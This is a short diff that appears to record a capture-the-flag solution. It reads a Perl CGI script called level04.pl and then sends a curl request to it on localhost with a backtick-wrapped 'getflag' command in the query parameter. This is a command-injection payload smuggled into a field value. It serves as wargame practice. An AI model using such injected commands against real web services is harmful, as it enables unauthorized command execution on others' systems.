@@ -1,0 +1,4 @@
+
+cat level04.pl
+
+curl 'localhost:4747/level04.pl?x=`getflag`'
